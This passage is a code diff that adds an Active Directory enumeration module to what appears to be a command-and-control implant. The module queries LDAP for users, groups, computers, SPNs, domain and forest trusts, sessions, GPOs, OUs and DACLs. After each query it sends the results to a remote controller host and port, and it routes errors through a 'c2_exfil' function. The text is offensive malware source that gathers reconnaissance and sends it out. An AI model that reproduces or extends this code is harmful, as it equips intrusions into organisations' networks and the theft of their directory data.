+        ad_append("{\"error\":\"LDAP connect failed\"}");
+        ad_flush(host, port);
+        return;
+    }
+
+    if (!subcmd || !subcmd[0] || strcmp(subcmd, "full") == 0) {
+        ad_enum_users(); ad_flush(host, port);
+        ad_enum_groups(); ad_flush(host, port);
+        ad_enum_computers(); ad_flush(host, port);
+        ad_enum_spns(); ad_flush(host, port);
+        ad_enum_trusts(); ad_flush(host, port);
+        ad_enum_sessions(); ad_flush(host, port);
+        ad_enum_gpos(); ad_flush(host, port);
+        ad_enum_ous(); ad_flush(host, port);
+        ad_enum_dacls(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "users") == 0) {
+        ad_enum_users(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "groups") == 0) {
+        ad_enum_groups(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "computers") == 0) {
+        ad_enum_computers(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "spns") == 0) {
+        ad_enum_spns(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "trusts") == 0) {
+        ad_enum_trusts(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "forest_trusts") == 0) {
+        ad_enum_forest_trusts(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "sessions") == 0) {
+        ad_enum_sessions(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "gpos") == 0) {
+        ad_enum_gpos(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "ous") == 0) {
+        ad_enum_ous(); ad_flush(host, port);
+    } else if (strcmp(subcmd, "dacls") == 0) {
+        ad_enum_dacls(); ad_flush(host, port);
+    } else {
+        ad_append("{\"error\":\"unknown subcmd: %s\"}", subcmd);
+        ad_flush(host, port);
+    }
+
+    ad_disconnect();
+}
+
+void bt_adenum(const char *subcmd) {
+    ad_run(subcmd, NULL, 0);
+}
+
+#endif
+
+int mod_adenum_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
+
+int mod_adenum_trigger(const char *host, int port) {
+#ifdef _WIN32
+    const char *arg = c2_cmd_get_arg();
+    ad_run(arg, host, port);
+#else
+    (void)host; (void)port;
+    c2_exfil("ADENUM", "{\"error\":\"AD enum is Windows-only\"}", 40);
+#endif
+    return 0;
+}
